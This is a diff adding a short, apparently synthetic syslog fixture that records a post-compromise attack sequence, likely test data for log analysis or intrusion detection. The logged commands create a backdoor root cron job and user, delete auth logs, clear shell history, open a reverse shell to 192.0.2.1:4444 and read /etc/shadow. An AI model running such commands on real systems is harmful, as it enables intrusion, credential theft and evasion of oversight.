@@ -1,0 +1,8 @@
+Dec 14 12:00:00 host01 crontab[100]: (root) REPLACE (root)
+Dec 14 12:00:01 host01 useradd[101]: new user: name=backup2, UID=1001, GID=1001, home=/home/backup2, shell=/bin/bash
+Dec 14 12:00:02 host01 sudo[102]: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/rm -f /var/log/auth.log
+Dec 14 12:00:03 host01 sudo[103]: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/bash -c 'history -c'
+Dec 14 12:00:04 host01 sudo[104]: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/bash -c 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'
+Dec 14 12:00:05 host01 sudo[105]: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+Dec 14 12:00:06 host01 sudo[106]: alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/cat /etc/passwd
+Dec 14 12:00:07 host01 crontab[107]: (root) LIST (root)
